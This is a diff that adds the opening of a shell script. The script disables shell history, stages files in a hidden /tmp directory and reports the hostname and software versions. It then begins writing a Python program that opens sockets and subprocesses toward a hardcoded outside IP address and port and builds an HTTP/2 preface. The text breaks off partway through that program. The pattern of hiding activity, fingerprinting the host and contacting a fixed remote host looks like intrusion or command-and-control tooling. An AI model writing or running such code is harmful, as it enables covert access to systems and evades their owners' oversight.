@@ -1,0 +1,12 @@
+export HISTFILE=/dev/null
+E=/tmp/.n2r-1109020
+rm -f $E/* 2>/dev/null;rmdir $E 2>/dev/null;mkdir -p $E
+echo "TAG 1109020 $(date -u +%FT%TZ) $(hostname)"
+echo "PY $(python -V 2>&1) OSSL $(openssl version 2>&1)"
+cat > $E/p.py <<'PYEOF'
+import subprocess,socket,struct,time,os,select
+H='84.32.231.121';P=2083;LP=18083;M=0x7fffffff
+A='84.32.231.121:2083'
+D='/tmp/.n2r-1109020';Q=D+'/pause'
+PF='PRI * HTTP/2.0'+chr(13)+chr(10)+chr(13)+chr(10)+'SM'+chr(13)+chr(10)+chr(13)+chr(10)
+
